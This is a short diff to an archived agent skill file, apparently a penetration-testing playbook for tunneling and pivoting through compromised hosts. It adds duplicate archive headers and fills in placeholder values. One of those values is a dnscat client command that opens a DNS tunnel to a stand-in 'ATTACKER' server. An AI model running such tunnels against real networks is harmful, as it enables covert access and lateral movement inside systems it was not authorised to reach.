@@ -1,10 +1,15 @@
 <!-- archived from /root/.hermes/skills/security/tunneling-and-pivoting/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/tunneling-and-pivoting/SKILL.md on 2026-10-21 -->
+
 ---
 name: tunneling-and-pivoting
 description: >-
   Tunneling and pivoting playbook. Use when establishing network tunnels through compromised hosts including SSH tunneling, Chisel, Ligolo-ng, socat, DNS/ICMP/HTTP tunneling, ProxyChains, and multi-layer pivoting strategies.
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/tunneling-and-pivoting`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/tunneling-and-pivoting/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/tunneling-and-pivoting`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/tunneling-and-pivoting/…')`，不要相对 `references/legacy/` 解析。
 
@@ -81,7 +86,7 @@ ssh -J jump1,jump2 user@TARGET
 Host internal-target
     HostName 10.10.10.100
     User admin
-    ProxyJump <EMAIL-REDACTED>
+    ProxyJump user@jumphost.example.com
 ```
 
 ---
@@ -249,7 +254,7 @@ iodine -f -P password t1.yourdomain.com
 # Server:
 ruby dnscat2.rb yourdomain.com
 # Client:
-./dnscat --dns=server=ATTACKER,port=53 --secret=<REDACTED>
+./dnscat --dns=server=ATTACKER,port=53 --secret=SHARED_SECRET
 ```
 
 ---
